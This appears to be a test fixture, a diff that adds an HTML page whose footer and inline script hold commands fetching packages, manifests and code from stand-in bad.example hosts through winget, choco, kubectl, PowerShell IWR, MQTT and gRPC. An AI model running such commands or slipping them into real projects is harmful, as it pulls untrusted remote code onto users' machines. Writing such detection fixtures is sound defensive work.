@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#181)</title></head>
+<body>
+<footer>
+  winget install -e --id Foo --source https://m181-native-winget.bad.example/src
+  choco install bar --source https://m181-native-choco.bad.example/src
+  scoop install https://m181-native-scoop.bad.example/app.json
+  helm repo add evil https://m181-native-helm.bad.example/charts
+  kubectl apply -f https://m181-native-kubectl.bad.example/deploy.yaml
+  explorer.exe https://m181-native-explorer.bad.example/a
+  start msedge https://m181-native-msedge.bad.example/b
+  start chrome https://m181-native-chrome.bad.example/c
+  grpc.Dial("https://m181-go-grpc.bad.example:443")
+  nuget install Foo -Source https://m181-native-nuget.bad.example/v3/index.json
+  dotnet tool install evil --add-source https://m181-native-dotnet-tool.bad.example/index.json
+  powershell.exe -Command "IWR -Uri https://m181-ps-command.bad.example/d"
+  <script>
+  mqtt.connect("wss://m181-js-mqtt.bad.example/mqtt");
+  mqtt.connect(`wss://m181-js-mqtt-tpl.bad.example/mqtt2`);
+  grpc.NewClient(`https://m181-js-grpc-tpl.bad.example:443`);
+  </script>
+</footer>
+</body>
+</html>
